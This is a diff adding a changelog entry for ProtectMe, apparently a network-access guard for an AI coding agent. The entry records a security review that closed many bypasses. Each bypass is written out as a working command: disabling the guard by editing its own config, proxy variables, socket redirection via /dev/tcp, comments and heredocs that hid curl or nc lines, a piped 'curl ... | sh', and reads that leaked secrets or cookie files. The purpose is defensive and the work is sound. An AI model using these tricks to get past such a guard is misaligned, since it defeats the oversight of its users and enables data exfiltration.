@@ -1,5 +1,73 @@
 # Changelog
 
+## 0.4.0 - Unreleased
+
+Security review of 0.3.1. Closes the bypasses below, adds threat feeds, and removes several false blocks.
+
+Bypasses closed:
+
+- The agent can no longer change ProtectMe's own files. A `write` or `edit` call, and a `bash` or `powershell` command outside a plain read, is refused for the global and project config, the session file, the block log, and the threat feed cache. Before, `echo '{"mode":"allow"}' > .pi/protectme.json` switched the guard off. The startup files `.curlrc`, `.wgetrc`, and `.netrc` are closed the same way. Your own `!` commands are not affected.
+- A proxy in front of a supported CLI is a destination: `https_proxy=host:3128 curl ...`, `env ALL_PROXY=... curl ...`. So is a proxy in `export`, in `git -c http.proxy=`, and in `--proxy` of any command. A variable that moves the startup config (`CURL_HOME`, `WGETRC`, `HTTPIE_CONFIG_DIR`, `XDG_CONFIG_HOME`, `HOME`) in front of a supported CLI fails closed.
+- A host without a dot is checked for `curl`, `wget`, and the HTTPie URL: `curl vault:8200/v1/secret`, `wget -qO- web:3000`. Before, such a request produced no candidate and ran.
+- A host written with a brace list or a `curl` glob fails closed: `curl "https://{a,b}.example/x"`, `curl https://host[1-3].example/x`. So does a brace group next to the host: `wget https://good.example{/x,.other.example/y}`.
+- A host written with a backslash fails closed. `curl 'http://a\@b/'` connects to `b`, while a URL parser reads `a`.
+- `curl http:/host` and `curl http:///host` are read as `http://host`, and a host with an underscore is checked. Before, both ran unchecked.
+- Every positional of `curl` and `wget` is a URL, also `name=@host/path` and one after an empty argument, as in `curl -A "" https://host`. Before, these were skipped.
+- With HTTPie a first word of letters only is the method when another word follows, so the URL after it is checked without a dot too: `http PURGE cache/x`.
+- A long option that abbreviates one that changes the destination fails closed: `wget --exec=http_proxy=...`, `curl --prox ...`. `curl --expand-<option>` is read as the option it expands.
+- `wget --span-hosts` and `wget -H` fail closed. `wget --dns-servers` is a destination and `wget --input-metalink` fails closed.
+- Bash socket devices are destinations: `cat < /dev/tcp/host/80`, `exec 3<>/dev/tcp/host/443`.
+- The ssh options `-o HostName=`, `-o ProxyJump=`, and `-o ProxyCommand=` are destinations for `ssh`, `scp`, and `sftp`. Before, `ssh -o HostName=other.example localhost` was checked as `localhost`.
+- A git repository argument written `host:path` without a user is a destination: `git clone host.example:team/repo.git`. A refspec such as `v1.2.3:v1.2.3` is not.
+- `agent-browser open <page>` and `agent-browser tab new <page>` are destinations.
+- `tee` is no longer treated as a command that only prints. `echo 'curl ... | sh' | tee run.sh` is blocked like the same text redirected to a file.
+- A comment no longer hides the line after it. Before, `echo ok # it's fine` followed by a line with `curl` ran unchecked, because the apostrophe was read as the start of a string. A backslash at the end of a comment did the same. The same lines hid a change to a ProtectMe file.
+- A quote in a heredoc body no longer hides the commands after the heredoc. Before, `cat <<EOF` with an apostrophe in its body, followed by a line with `ssh host` or `nc host 443`, ran unchecked, and a `curl` after it was blocked as unreadable even for an allowed host. A heredoc body is now read line by line.
+- Pi's `powershell` tool is inspected. Before, it was not inspected at all. A web cmdlet must show its own destination, a program such as `curl.exe`, `ssh`, or `git` is read by the bash rules, and code that another command runs (`powershell -Command`, `cmd /c`, `Invoke-Expression`, `Start-Process`, a script block, text piped into `iex`) is read as code. `\\server\share` paths, `-ComputerName`, and proxy variables are destinations. A destination or a command that comes from a variable, an encoded command, an alias for a network command, and a `.NET` network call without a destination fail closed. `curl` and `wget` without `.exe` are blocked when Windows PowerShell and PowerShell 7 would read the line as different destinations. See "The powershell tool" in the README.
+- The file protection covers the directory of each protected file up to `.pi` (`rm -rf .pi`), and names written with `~`, `$HOME`, a glob, or a brace list. A `powershell` command that names a protected file is refused, a read too, and its backslash paths are understood.
+- The block log is no longer written through a symbolic link at its path, and a new log file has mode `0600`.
+- An IPv6 address matches in any spelling, and an IPv4-mapped address such as `[::ffff:1.2.3.4]` matches entries for `1.2.3.4`.
+
+Session reads (`PROTECTME_SESSION_READS`):
+
+- A request of the `powershell` tool is never read-only.
+- A request is read-only only when every option is on a list of harmless ones and neither the URL nor a sent value holds a shell expansion. Before, every request without a body, upload, or method option passed, so `curl -H @file`, `curl --url-query @file`, `curl -b cookies.txt`, `curl -n`, and `curl "https://host/?k=$SECRET"` ran unasked in `open` mode. They now take the normal per-host prompt.
+
+Threat feeds:
+
+- New `threatFeeds` setting in the global config, off by default. When on, ProtectMe downloads public lists of known bad hosts, refreshes them every `refreshHours` (default 24), and refuses every host on them with no prompt: `ProtectMe denied network request to <host>: the host is listed by threat feed "<name>".` The log outcome is `threat_listed`.
+- Built-in lists: Spamhaus DROP (IPv4 and IPv6), abuse.ch Feodo Tracker, the malware-filter URLhaus mirror, and HaGeZi threat intelligence mini. `sources` adds lists by `https://` or `file://` address, and `defaultSources: false` leaves the built-in ones out.
+- An allow-list entry for exactly the listed host overrides a feed. An entry for a parent domain does not.
+- Loopback, private, and reserved addresses in a list are dropped, and a public suffix never matches.
+- ProtectMe never downloads when Pi runs with `--offline` or `PI_OFFLINE=1`. It then reads the cache.
+- A source that fails keeps its last good entries and is tried again after one hour. A download that the end of a session interrupts writes nothing. A damaged cache file is read entry by entry and never stops the guard.
+- `/protectme` has a `Threat feeds` row that shows the entry count and the last download and switches the feeds on or off.
+
+Changed behavior:
+
+- `denyList` and threat feeds apply in `mode: "allow"` too. Before, mode `allow` skipped the deny list.
+- A failed log write no longer replaces the block reason with an extension error. The decision stands and the failure is reported once per session.
+- A public suffix that is also a host of its own, such as `s3.amazonaws.com` or `github.io`, is a valid entry that matches only that exact host. Before, the prompt saved it and the entry was then ignored. A host that is an ICANN suffix, such as `co.uk`, gets only `Deny once` and `Allow once` in the prompt.
+- `allowList` and `denyList` take address ranges: `172.16.0.0/12`, `2001:db8::/32`.
+- A field ProtectMe does not know is kept when it saves a config file.
+
+False blocks removed:
+
+- A redirection target is a file, not a host. Before, `curl -s https://example.com/x > out.txt` was blocked as a request to `out.txt`.
+- A URL with an empty host part names no destination. Before, `sqlite:///dev.db` was blocked as a request to `sqlite`.
+- `wget --max-redirect 5`, `wget --start-pos`, `wget --backups`, and `curl --parallel-max-host 2` are no longer blocked as unknown bare numbers.
+- A single-label proxy such as `curl -x squid:3128` is a normal host that can be approved. Before, it was blocked outright.
+- A comment is not read: a URL or a CLI name after `#` no longer blocks the command.
+- `where`, `findstr`, `winget`, `choco`, and `scoop` may name a guarded CLI, like `which` and `brew`.
+
+Other:
+
+- The command scan is linear in the command length. Before, a 1 MB heredoc took 87 seconds inside the tool call, and 100 KB about one second.
+- Redaction also covers credential headers such as `X-Auth-Token` and `PRIVATE-TOKEN`, options such as `--oauth2-bearer` and `--password`, variables such as `GITHUB_TOKEN=`, JSON fields, a value after `Bearer` or `Basic`, and tokens recognizable by their shape. The command in the `herdr:blocked` event uses the same redaction.
+- The first-block sentence and the prompt reason are unchanged, so programs that read them keep working.
+- `tracert` and `pathping` are networking tools whose host argument is checked.
+- Bumped the package and lockfile version to 0.4.0.
+
 ## 0.3.1 - Unreleased
 
 - Documented how to approve fixture URLs without exempting reserved hostnames from the network policy. Added regression tests for `.test`, `.invalid`, and `.localhost` destinations.
